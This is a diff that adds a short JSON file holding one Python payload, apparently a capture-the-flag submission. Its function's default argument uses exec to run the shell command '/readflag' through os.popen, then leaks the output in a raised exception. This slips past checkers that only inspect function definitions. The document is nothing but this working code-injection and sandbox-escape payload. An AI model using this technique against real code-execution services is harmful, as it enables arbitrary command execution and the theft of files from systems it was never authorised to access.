@@ -1,0 +1,3 @@
+{
+  "code": "def _x(_v=exec(\"raise Exception(__import__('os').popen('/readflag').read().strip())\")):\n    pass"
+}
